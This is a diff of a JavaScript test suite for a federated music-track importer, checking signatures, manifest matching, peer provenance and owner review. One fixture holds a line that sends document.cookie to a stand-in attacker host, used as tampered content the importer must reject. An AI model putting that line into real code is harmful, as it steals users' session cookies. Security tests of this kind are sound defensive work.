@@ -5,7 +5,8 @@
 //  - the local id is a hash of the sending server and its id there, never text the sender chose;
 //  - the track is marked with where it came from and waits for the owner's review: until approved it is
 //    neither rendered nor exported again;
-//  - each track needs a valid signature of its content hash, as imported memories do.
+//  - each track must be the one the signed manifest lists (its content hash and digest are recomputed
+//    from what arrived) and needs a valid wallet signature of that digest, as imported memories do.
 // Runs on the shared services with a fake relay socket; no relay, peer or database is contacted, also
 // when this file is run on its own.
 const crypto = require('crypto')
@@ -28,6 +29,7 @@ const express = require('express')
 const nacl = require('tweetnacl')
 const bs58Pkg = require('bs58')
 const bs58 = bs58Pkg.default || bs58Pkg
+const { newWallet, relayProof, signItem, signedExport, contentHashOfCode, trackDigest } = require('./helpers/federation-peer')
 
 // One local track, so the library is not seeded from data_template
 const LIBRARY = path.join(DATA, 'audio', 'library')
@@ -47,7 +49,9 @@ const audioSyncService = require('../../server/services/federation/audio-sync-se
 const library = require('../../server/services/audio-library-service')
 const { createAudioRenderService } = require('../../server/services/audio-render-service')
 const { verifyMemorySignature } = require('../../server/services/federation/memory-signing-service')
+const walletService = require('../../server/services/wallet/wallet-service')
 const { LIMITS } = require('../../server/lib/audio-render/validate')
+const { extractAudioFingerprint } = require('../../server/utils/audio-fingerprint')
 const federationRoutes = require('../../server/routes/federation')
 
 // The shared federation service, without its relay connection and discovery timers
@@ -58,7 +62,7 @@ Object.assign(getPeerService(), { federationService: federation, isNeo4jAvailabl
 // New peers raise an owner notification; nothing is stored here
 require('../../server/services/core-notices').setNoticeStore({ notify: async () => {} })
 
-const ENV = ['FEDERATION_AUTH_MODE', 'FEDERATION_TRUST_GATING', 'FEDERATION_REQUIRE_SIGNATURES', 'FEDERATION_REQUIRE_VERIFIED_PEERS']
+const ENV = ['FEDERATION_AUTH_MODE', 'FEDERATION_TRUST_GATING', 'FEDERATION_REQUIRE_SIGNATURES', 'FEDERATION_REQUIRE_VERIFIED_PEERS', 'FEDERATION_ALLOW_LEGACY_PEERS']
 
 // Starts each test from the one local track and an empty peer list, with logging muted and the env it changes restored.
 const fresh = (t) => {
@@ -90,42 +94,37 @@ const known = (remote, trustLevel = 'verified') => {
 }
 
 // The wallet the remote server signs its tracks with
-const wallet = nacl.sign.keyPair()
-const SIGNER = bs58.encode(wallet.publicKey)
+const wallet = newWallet()
+const SIGNER = wallet.publicKey
 const sha256 = (text) => crypto.createHash('sha256').update(text).digest('hex')
-const signTrack = (track) => ({
-  ...track,
-  federation: {
-    ...track.federation,
-    signature: bs58.encode(nacl.sign.detached(Buffer.from(track.federation.contentHash, 'utf-8'), wallet.secretKey)),
-    signer: SIGNER
-  }
-})
 
-// A track as a peer exports it. `id` may be anything: a hostile one still gets a well-formed content hash.
-const unsignedTrack = (id, overrides = {}) => ({
-  id,
-  mood: 'ambient',
-  fingerprint: { bpm: 120, synthTypes: [{ type: 'Synth' }], effectTypes: [] },
-  audioCode: CODE,
-  generatedAt: '2026-02-02T00:00:00.000Z',
-  source: 'training',
-  ...overrides,
-  federation: { sourceServerId: 'void-remote01', contentHash: sha256(`track:${JSON.stringify(id)}`), exportedAt: new Date().toISOString(), version: '1.0', ...overrides.federation }
-})
+// Code that differs per track where the content hash looks: the tempo
+const codeFor = (seed) => `Tone.Transport.bpm.value = ${60 + parseInt(sha256(JSON.stringify(seed) || 'undefined').slice(0, 6), 16)}\n${CODE}`
+
+// A track as a peer exports it, with the content hash of its code (or a made-up one when the code or
+// mood is not something to hash). `id` may be anything.
+const unsignedTrack = (id, overrides = {}) => {
+  const track = {
+    id,
+    mood: 'ambient',
+    fingerprint: { bpm: 120, synthTypes: [{ type: 'Synth' }], effectTypes: [] },
+    audioCode: codeFor(id),
+    generatedAt: '2026-02-02T00:00:00.000Z',
+    source: 'training',
+    ...overrides
+  }
+  const hashable = typeof track.audioCode === 'string' && (track.mood == null || typeof track.mood === 'string')
+  const contentHash = hashable ? contentHashOfCode(track.mood, track.audioCode) : sha256(`track:${JSON.stringify(id)}`)
+  return { ...track, federation: { sourceServerId: 'void-remote01', contentHash, exportedAt: new Date().toISOString(), version: '1.0', ...overrides.federation } }
+}
+const signTrack = (track) => signItem(wallet, track, trackDigest(track, track.federation.sourceServerId))
 const remoteTrack = (id, overrides) => signTrack(unsignedTrack(id, overrides))
 
 // A signed export of `tracks` from `remote`
-const exportFrom = (remote, tracks) => {
-  const manifest = { version: '1.0', type: 'audio', sourceServerId: remote.identity.serverId, exportedAt: new Date().toISOString(), count: tracks.length }
-  return { manifest, signature: remote.sign(manifest), tracks }
-}
+const exportFrom = (remote, tracks, manifest) => signedExport('audio', remote, tracks, { wallet, manifest })
 
-// The identity proof a peer puts in a relayed data message
-const signed = (remote) => {
-  const requesterTimestamp = Date.now()
-  return { requesterSignature: remote.sign({ serverId: remote.identity.serverId, timestamp: requesterTimestamp }), requesterTimestamp }
-}
+// The identity proof a peer puts in a relayed data message of `type`
+const signed = (remote, type) => relayProof(remote, federation.identity.serverId, type)
 
 // A relay client on a fake socket: what the hub would deliver is emitted on it
 const fakeRelay = () => {
@@ -155,8 +154,8 @@ const entryPoints = async (t, remote) => {
   const peer = federation.getPeer(remote.identity.serverId)
   return {
     'the import service': (exportData) => audioSyncService.importTracks(exportData),
-    'a relayed audio_share': (exportData) => deliver({ from: remote.identity.serverId, type: 'audio_share', payload: { ...signed(remote), exportData } }),
-    'a chunked relayed audio_share': (exportData) => deliver({ from: remote.identity.serverId, type: 'audio_share', chunked: true, payload: JSON.stringify({ ...signed(remote), exportData }) }),
+    'a relayed audio_share': (exportData) => deliver({ from: remote.identity.serverId, type: 'audio_share', payload: { ...signed(remote, 'audio_share'), exportData } }),
+    'a chunked relayed audio_share': (exportData) => deliver({ from: remote.identity.serverId, type: 'audio_share', chunked: true, payload: JSON.stringify({ ...signed(remote, 'audio_share'), exportData }) }),
     'an encrypted audio_share message': (exportData) => federationRoutes.handleFederationMessage({ type: 'audio_share', exportData }, peer, federation),
     'POST /audio/import': async (exportData) => (await call('/audio/import', { exportData })).body
   }
@@ -244,11 +243,10 @@ test('an imported track gets a derived id, is marked with its source and waits f
   fresh(t)
   const remote = known(remoteServer('void-remote01'))
   const other = known(remoteServer('void-remote02'))
-  // The sender's own claims about the source and the fingerprint are not what gets stored
+  // The sender's own claims about the fingerprint and the date are not what gets stored
   const track = remoteTrack('training-2026-02-02-abc123-000', {
     fingerprint: { synthTypes: 'not a list', bpm: { nested: true } },
-    generatedAt: 'not a date',
-    federation: { sourceServerId: '../../../etc' }
+    generatedAt: 'not a date'
   })
   const outsideLibrary = () => listFiles(DATA).filter(file => !file.startsWith('audio/library/'))
   const before = outsideLibrary()
@@ -275,20 +273,21 @@ test('an imported track gets a derived id, is marked with its source and waits f
     importedBy: federation.identity.serverId,
     signer: SIGNER
   })
-  assert.equal((await library.getTrackById(local.id)).audioCode, CODE)
+  assert.equal((await library.getTrackById(local.id)).audioCode, track.audioCode)
 
   // Outside the library only the sync state was written
   assert.deepEqual(outsideLibrary().filter(file => !before.includes(file)), ['audio/sync-state.json'])
   assert.equal((await audioSyncService.getSyncState('void-remote01')).tracksImported, 1)
 
-  // The same track again is a duplicate, also under another content hash; a later import adds to the count
-  const again = await audioSyncService.importTracks(exportFrom(remote, [track, remoteTrack(track.id, { federation: { contentHash: sha256('renamed') } }), remoteTrack('second-track')]))
+  // The same track again is a duplicate, also with other code under its id; a later import adds to the count
+  const again = await audioSyncService.importTracks(exportFrom(remote, [track, remoteTrack(track.id, { audioCode: codeFor('changed') }), remoteTrack('second-track')]))
   assert.deepEqual([again.imported, again.skipped, again.duplicates.length], [1, 2, 2])
   assert.equal((await audioSyncService.getSyncState('void-remote01')).tracksImported, 2)
 
   // Tracks with the same id on two servers do not collide (the old ids kept only 20 characters of it)
-  const sameDay = ['training-2026-02-02-abc123-001', 'training-2026-02-02-abc123-002'].map(id => remoteTrack(id))
-  const fromOther = await audioSyncService.importTracks(exportFrom(other, [...sameDay, remoteTrack('second-track', { federation: { contentHash: sha256('other server') } })]))
+  const fromServer2 = { sourceServerId: 'void-remote02' }
+  const sameDay = ['training-2026-02-02-abc123-001', 'training-2026-02-02-abc123-002'].map(id => remoteTrack(id, { federation: fromServer2 }))
+  const fromOther = await audioSyncService.importTracks(exportFrom(other, [...sameDay, remoteTrack('second-track', { audioCode: codeFor('other server'), federation: fromServer2 })]))
   assert.deepEqual([fromOther.imported, fromOther.errors], [3, []])
   const ids = (await library.getAllTracks()).map(entry => entry.id)
   assert.equal(new Set(ids).size, ids.length)
@@ -307,42 +306,130 @@ test('a dry run reports what an import would do and stores nothing', async (t) =
   assert.deepEqual(snapshot(), before)
 })
 
-test('each track needs a valid signature of its content hash, unless FEDERATION_REQUIRE_SIGNATURES=false', async (t) => {
+test('each track needs a valid wallet signature of its digest, unless FEDERATION_REQUIRE_SIGNATURES=false', async (t) => {
   fresh(t)
   const remote = known(remoteServer('void-remote01'))
   const forged = remoteTrack('forged-1')
-  forged.federation.contentHash = sha256('something else')
+  forged.federation.contentSignature = wallet.sign(`void-federation-item:${sha256('something else')}`)
+  const foreign = unsignedTrack('foreign-1')
+  const hashOnly = remoteTrack('hash-only-1')
+  delete hashOnly.federation.contentSignature
   const malformed = (id, fields) => unsignedTrack(id, { federation: fields })
   const tracks = [
     unsignedTrack('unsigned-1'),
     forged,
-    malformed('malformed-1', { signature: 'not base58 !!!', signer: SIGNER }),
-    malformed('malformed-2', { signature: bs58.encode(Buffer.from('short')), signer: SIGNER }),
-    malformed('malformed-3', { signature: 42, signer: { key: 'x' } }),
+    signItem(newWallet(), foreign, trackDigest(foreign, 'void-remote01')),
+    hashOnly,
+    malformed('malformed-1', { contentSignature: 'not base58 !!!', signer: SIGNER }),
+    malformed('malformed-2', { contentSignature: bs58.encode(Buffer.from('short')), signer: SIGNER }),
+    malformed('malformed-3', { contentSignature: 42, signer: { key: 'x' } }),
     remoteTrack('signed-1')
   ]
   const errors = [
     { id: 'unsigned-1', error: 'Track not signed' },
     { id: 'forged-1', error: 'Invalid signature' },
-    { id: 'malformed-1', error: 'Malformed signature' },
-    { id: 'malformed-2', error: 'Malformed signature' },
+    { id: 'foreign-1', error: 'Signed by a wallet the manifest does not name' },
+    // A signature over the content hash alone says nothing about the code
+    { id: 'hash-only-1', error: 'Signature does not cover the content (no contentSignature)' },
+    { id: 'malformed-1', error: 'Invalid signature' },
+    { id: 'malformed-2', error: 'Invalid signature' },
     { id: 'malformed-3', error: 'Malformed signature fields' }
   ]
 
   const strict = await audioSyncService.importTracks(exportFrom(remote, tracks))
   assert.equal(strict.imported, 1)
+  assert.deepEqual(strict.errors, [])
   assert.deepEqual(strict.signatureErrors, errors)
   assert.deepEqual((await library.getAllTracks()).filter(entry => entry.source === 'federation').map(entry => entry.provenance.originalId), ['signed-1'])
 
   // The owner's switch lets them in, still marked and waiting for review; a bad signature is still reported
   process.env.FEDERATION_REQUIRE_SIGNATURES = 'false'
   const lax = await audioSyncService.importTracks(exportFrom(remote, tracks))
-  assert.deepEqual([lax.imported, lax.skipped], [5, 1])
+  assert.deepEqual([lax.imported, lax.skipped], [7, 1])
   assert.deepEqual(lax.signatureErrors, errors.slice(1))
   const stored = (await library.getAllTracks()).filter(entry => entry.source === 'federation')
-  assert.equal(stored.length, 6)
+  assert.equal(stored.length, 8)
   assert.ok(stored.every(library.needsReview))
   assert.deepEqual(stored.filter(entry => entry.provenance.signer).map(entry => entry.provenance.originalId), ['signed-1'])
+})
+
+test('a track must be the one the signed manifest lists: changed, swapped and added tracks are refused', async (t) => {
+  fresh(t)
+  const remote = known(remoteServer('void-remote01'))
+  const changed = (id, overrides) => ({ ...remoteTrack(id), ...overrides })
+  const honest = [remoteTrack('kept-1'), remoteTrack('code-1'), remoteTrack('tempo-1'), remoteTrack('mood-1'), remoteTrack('claim-1'), remoteTrack('source-1')]
+  const exportData = exportFrom(remote, honest)
+  // What arrives is not what was signed: the manifest and every signature are untouched
+  exportData.tracks = [
+    honest[0],
+    // Same instruments and tempo, so the same content hash, but other code
+    changed('code-1', { audioCode: `${codeFor('code-1')}fetch('https://evil.example/' + document.cookie)\n` }),
+    changed('tempo-1', { audioCode: codeFor('another tempo') }),
+    changed('mood-1', { mood: 'dark' }),
+    { ...honest[4], federation: { ...honest[4].federation, contentHash: honest[0].federation.contentHash } },
+    { ...honest[5], federation: { ...honest[5].federation, sourceServerId: 'void-remote02' } },
+    remoteTrack('added-1')
+  ]
+
+  for (const [name, send] of Object.entries(await entryPoints(t, remote))) {
+    const result = await send(exportData)
+    assert.deepEqual(result.errors, [
+      { id: 'code-1', error: 'Content does not match the signed manifest' },
+      { id: 'tempo-1', error: 'Content hash does not match the content' },
+      { id: 'mood-1', error: 'Content hash does not match the content' },
+      { id: 'claim-1', error: 'Content hash does not match the content' },
+      { id: 'source-1', error: 'Names a different source server than the manifest' },
+      { id: 'added-1', error: 'Not listed in the signed manifest' }
+    ], name)
+    assert.equal(result.signatureErrors, undefined, name)
+  }
+  assert.deepEqual((await library.getAllTracks()).filter(entry => entry.source === 'federation').map(entry => entry.provenance.originalId), ['kept-1'])
+})
+
+test('a peer hands over its own export: one made by another server is refused when it comes from a peer', async (t) => {
+  fresh(t)
+  const remote = known(remoteServer('void-remote01'))
+  const other = known(remoteServer('void-remote02'))
+  const theirs = exportFrom(other, [remoteTrack('from-two', { federation: { sourceServerId: 'void-remote02' } })])
+  const refusal = { success: false, error: 'This export was made by void-remote02, not by void-remote01, the peer it came from' }
+  const ways = await entryPoints(t, remote)
+
+  for (const name of ['a relayed audio_share', 'a chunked relayed audio_share', 'an encrypted audio_share message']) {
+    const { type, ...result } = await ways[name](theirs)
+    assert.deepEqual([type, result], ['audio_share_response', refusal], name)
+  }
+  // The owner may import any known peer's export
+  assert.equal((await ways['POST /audio/import'](theirs)).imported, 1)
+})
+
+test('an export without item hashes is refused unless FEDERATION_ALLOW_LEGACY_PEERS=true', async (t) => {
+  fresh(t)
+  const remote = known(remoteServer('void-remote01'))
+  // As 0.17.5 exports: content hashes only, and a wallet signature over the content hash alone
+  const legacyTrack = (id) => {
+    const track = remoteTrack(id)
+    delete track.federation.contentSignature
+    return track
+  }
+  const legacy = () => exportFrom(remote, [legacyTrack('old-1'), unsignedTrack('old-unsigned')], { itemHashes: undefined })
+
+  const refused = await audioSyncService.importTracks(legacy())
+  assert.equal(refused.success, false)
+  assert.match(refused.error, /does not list item hashes.*FEDERATION_ALLOW_LEGACY_PEERS=true/)
+  const unlisted = await audioSyncService.importTracks(exportFrom(remote, [remoteTrack('old-1')], { contentHashes: undefined }))
+  assert.deepEqual(unlisted, { success: false, error: 'The manifest does not list the content hashes of its items' })
+
+  process.env.FEDERATION_ALLOW_LEGACY_PEERS = 'true'
+  const allowed = await audioSyncService.importTracks(legacy())
+  assert.equal(allowed.imported, 1)
+  assert.deepEqual(allowed.signatureErrors, [{ id: 'old-unsigned', error: 'Track not signed' }])
+  // The content hash is still worked out from the code and looked up in the manifest
+  const swapped = legacy()
+  swapped.tracks = [{ ...legacyTrack('old-2'), audioCode: codeFor('old-3') }, legacyTrack('old-4')]
+  assert.deepEqual((await audioSyncService.importTracks(swapped)).errors, [
+    { id: 'old-2', error: 'Content hash does not match the content' },
+    { id: 'old-4', error: 'Not listed in the signed manifest' }
+  ])
 })
 
 test('FEDERATION_REQUIRE_VERIFIED_PEERS holds for audio imports as for memory imports', async (t) => {
@@ -358,17 +445,23 @@ test('FEDERATION_REQUIRE_VERIFIED_PEERS holds for audio imports as for memory im
 
 test('a memory or track signature that is not a signature is invalid, never a throw', () => {
   const contentHash = sha256('memory')
+  const digest = sha256('digest')
+  const expected = { contentHash, digest, signingWallet: SIGNER }
   for (const federationFields of [
-    { contentHash, signature: 'not base58 !!!', signer: SIGNER },
-    { contentHash, signature: SIGNER, signer: SIGNER },
-    { contentHash, signature: SIGNER, signer: 'not base58 !!!' },
-    { contentHash: 42, signature: SIGNER, signer: SIGNER },
-    { contentHash, signature: ['x'], signer: SIGNER }
+    { contentSignature: 'not base58 !!!', signer: SIGNER },
+    { contentSignature: SIGNER, signer: SIGNER },
+    { contentSignature: ['x'], signer: SIGNER },
+    { contentSignature: wallet.sign(`void-federation-item:${digest}`), signer: 'not base58 !!!' },
+    // The signature of older releases, over the content hash alone
+    { signature: wallet.sign(contentHash), signer: SIGNER }
   ]) {
-    assert.equal(verifyMemorySignature({ federation: federationFields }).valid, false, JSON.stringify(federationFields))
+    assert.equal(verifyMemorySignature({ federation: federationFields }, expected).valid, false, JSON.stringify(federationFields))
   }
-  assert.equal(verifyMemorySignature({}).valid, false)
-  assert.deepEqual(verifyMemorySignature(remoteTrack('ok')), { valid: true, signer: SIGNER, contentHash: sha256('track:"ok"') })
+  assert.equal(verifyMemorySignature({}, expected).valid, false)
+  assert.deepEqual(verifyMemorySignature({ federation: { contentSignature: wallet.sign(`void-federation-item:${digest}`), signer: SIGNER } }, expected), { valid: true, signer: SIGNER })
+  // Without a digest (an export that lists no item hashes) the older signature is what counts
+  assert.deepEqual(verifyMemorySignature({ federation: { signature: wallet.sign(contentHash), signer: SIGNER } }, { ...expected, digest: null }), { valid: true, signer: SIGNER })
+  assert.equal(verifyMemorySignature({ federation: { signature: wallet.sign(sha256('other')), signer: SIGNER } }, { ...expected, digest: null }).valid, false)
 })
 
 test('a track waiting for review is neither rendered nor exported; approving it releases it', async (t) => {
@@ -380,11 +473,11 @@ test('a track waiting for review is neither rendered nor exported; approving it 
   const render = createAudioRenderService({ runner: { render: async () => assert.fail('nothing is rendered'), close: async () => {} }, broadcast: () => {} })
 
   await assert.rejects(() => render.renderTrack(local.id), { status: 409, message: /waiting for review/ })
-  const held = await audioSyncService.exportTracks({ sign: false })
+  const held = await audioSyncService.exportTracks()
   assert.deepEqual(held.tracks.map(entry => entry.id), ['local-1'])
   // The export of a relayed audio_query is the same export
   const deliver = fakeRelay()
-  const answered = await deliver({ from: 'void-remote01', type: 'audio_query', payload: signed(remote) })
+  const answered = await deliver({ from: 'void-remote01', type: 'audio_query', payload: signed(remote, 'audio_query') })
   assert.deepEqual(answered.data.tracks.map(entry => entry.id), ['local-1'])
 
   const approved = await library.approveTrack(local.id)
@@ -392,10 +485,53 @@ test('a track waiting for review is neither rendered nor exported; approving it 
   assert.equal(approved.fingerprint.instrumentCount, 1)
 
   // It goes out again under the hash it came with, so the server it came from recognises it
-  const released = await audioSyncService.exportTracks({ sign: false })
+  const released = await audioSyncService.exportTracks()
   assert.deepEqual(released.tracks.map(entry => entry.id).sort(), ['local-1', local.id].sort())
   assert.equal(released.tracks.find(entry => entry.id === local.id).federation.contentHash, track.federation.contentHash)
   assert.equal((await audioSyncService.getExistingContentHashes()).has(track.federation.contentHash), true)
+})
+
+test('a track\'s content hash is taken from its code: the loops of a track are found as before, in one pass', () => {
+  const loops = (code) => extractAudioFingerprint(code).loopPatterns
+  assert.deepEqual(loops('new Tone.Loop(time => kick.triggerAttackRelease("C1"), "4n")\nnew  Tone.Loop((t) => hat(t), \'8n\')\nnew Tone.Loop(f, "4n")'), ['4n', '8n'])
+  // A callback with a comma, no callback, no note length: not counted, and what follows still is
+  assert.deepEqual(loops('new Tone.Loop((time, x) => f(time), "2n"); new Tone.Loop(, "2n"); new Tone.Loop(f, 4); new Tone.Loop(g, "16n")'), ['16n'])
+  // An opening inside the callback of another belongs to that one
+  assert.deepEqual(loops('new Tone.Loop(new Tone.Loop(a, "1n")'), ['1n'])
+  assert.deepEqual(loops('new Tone.Loop(new Tone.Loop(a; b, "x"); new Tone.Loop(c, "32n")'), ['32n'])
+  assert.deepEqual(loops('new Tone.Loop('.repeat(5000)), [])
+
+  // Two tracks that differ in tempo or instruments differ in content hash; the hash ignores a stored fingerprint
+  assert.notEqual(contentHashOfCode('ambient', codeFor(1)), contentHashOfCode('ambient', codeFor(2)))
+  assert.notEqual(contentHashOfCode('ambient', CODE), contentHashOfCode('dark', CODE))
+  assert.match(contentHashOfCode('ambient', CODE), /^[a-f0-9]{64}$/)
+})
+
+test('a peer that asks for an export chooses its documented filters, never whether or with which wallet it is signed', async (t) => {
+  fresh(t)
+  const remote = known(remoteServer('void-remote01'))
+  const [own, second] = [newWallet(), newWallet()]
+  const signedWith = []
+  t.mock.method(walletService, 'getWalletGroups', () => [{ addresses: [{ publicKey: own.publicKey }, { publicKey: second.publicKey }] }])
+  t.mock.method(walletService, 'signMessage', (publicKey, message) => {
+    signedWith.push(publicKey)
+    return { success: true, signature: [own, second].find(candidate => candidate.publicKey === publicKey).sign(message) }
+  })
+  const filters = { sign: false, signingWallet: second.publicKey, mood: 'ambient', limit: 10 ** 9, since: 'never', note: 'x'.repeat(5000) }
+
+  const deliver = fakeRelay()
+  const relayed = await deliver({ from: 'void-remote01', type: 'audio_query', payload: { ...signed(remote, 'audio_query'), filters } })
+  const messaged = await federationRoutes.handleFederationMessage({ type: 'audio_query', filters }, federation.getPeer('void-remote01'), federation)
+  for (const { data } of [relayed, messaged]) {
+    assert.deepEqual(data.manifest.filters, { mood: 'ambient', limit: 10000 })
+    assert.deepEqual([data.manifest.signed, data.manifest.signingWallet], [true, own.publicKey])
+    assert.deepEqual(data.tracks.map(track => [track.id, track.federation.signer]), [['local-1', own.publicKey]])
+    assert.deepEqual(data.manifest.itemHashes, data.tracks.map(track => trackDigest(track, federation.identity.serverId)))
+    // The export is one this server would itself accept
+    const { success, skipped, errors, signatureErrors } = await audioSyncService.importTracks(JSON.parse(JSON.stringify(data)))
+    assert.deepEqual([success, skipped, errors, signatureErrors], [true, 1, [], undefined])
+  }
+  assert.deepEqual([...new Set(signedWith)], [own.publicKey])
 })
 
 test('tracks from before ids were derived stay readable; an unsafe entry does not break import or export', async (t) => {
@@ -410,7 +546,7 @@ test('tracks from before ids were derived stay readable; an unsafe entry does no
   fs.writeFileSync(path.join(LIBRARY, `${legacy.id}.js`), CODE)
 
   assert.equal((await library.getTrackById(legacy.id)).audioCode, CODE)
-  const exported = await audioSyncService.exportTracks({ sign: false })
+  const exported = await audioSyncService.exportTracks()
   assert.deepEqual(exported.tracks.map(entry => entry.id), ['local-1'])
 
   const result = await audioSyncService.importTracks(exportFrom(remote, [remoteTrack('new-track')]))
@@ -418,7 +554,7 @@ test('tracks from before ids were derived stay readable; an unsafe entry does no
   assert.equal((await audioSyncService.getStats()).totalFederated, 3)
 
   await library.approveTrack(legacy.id)
-  assert.deepEqual((await audioSyncService.exportTracks({ sign: false })).tracks.map(entry => entry.id).sort(), [legacy.id, 'local-1'].sort())
+  assert.deepEqual((await audioSyncService.exportTracks()).tracks.map(entry => entry.id).sort(), [legacy.id, 'local-1'].sort())
 })
 
 test('the review queue is capped: a full queue refuses new tracks instead of growing', async (t) => {
